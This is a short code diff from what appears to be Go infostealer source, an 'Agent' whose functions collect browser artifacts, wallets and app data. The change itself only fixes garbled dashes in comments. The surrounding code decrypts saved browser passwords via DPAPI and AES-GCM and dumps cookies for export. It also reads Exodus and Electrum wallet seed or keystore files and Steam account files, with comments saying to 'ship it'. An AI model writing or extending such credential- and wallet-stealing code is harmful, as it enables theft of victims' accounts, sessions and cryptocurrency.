@@ -241,7 +241,7 @@ func (a *Agent) collectBrowserArtifacts() {
 			}
 			base := filepath.Join(browser.Root, profile.Name())
 
-			// Saved passwords â€“ real plaintext via DPAPI + AES-GCM.
+			// Saved passwords – real plaintext via DPAPI + AES-GCM.
 			for _, row := range readLogins(filepath.Join(base, "Login Data"), key, 40) {
 				a.log("browser.passwords", "passwords", map[string]interface{}{
 					"url":      row.OriginURL,
@@ -280,7 +280,7 @@ func (a *Agent) collectBrowserArtifacts() {
 				})
 			}
 
-			// Cookies â€“ decrypted, one entry per cookie so they can be filtered and exported.
+			// Cookies – decrypted, one entry per cookie so they can be filtered and exported.
 			for _, c := range readCookies(filepath.Join(base, "Network", "Cookies"), key, 250) {
 				a.log("browser.cookies", "cookies", map[string]interface{}{
 					"domain":   c.Domain,
@@ -368,7 +368,7 @@ func (a *Agent) collectWallets() {
 			"path":   c.Path,
 			"size":   dirSize(c.Path),
 		}
-		// Exodus and Electrum keep a decryptable seed/keystore on disk â€“ ship it.
+		// Exodus and Electrum keep a decryptable seed/keystore on disk – ship it.
 		if c.File != "" {
 			if raw, err := os.ReadFile(filepath.Join(c.Path, c.File)); err == nil {
 				entry["file"] = c.File
@@ -562,7 +562,7 @@ func (a *Agent) collectApps() {
 			"size":  info.Size(),
 			"count": countFiles(filepath.Join(local, "Steam", "config"), "loginusers.vdf"),
 		}
-		// Steam keeps account names in loginusers.vdf â€“ plaintext, so ship it.
+		// Steam keeps account names in loginusers.vdf – plaintext, so ship it.
 		if raw, err := os.ReadFile(filepath.Join(local, "Steam", "config", "loginusers.vdf")); err == nil && len(raw) < 64*1024 {
 			accounts := unique(steamAccountRe.FindAllString(string(raw), -1), 10)
 			entry["accounts"] = accounts
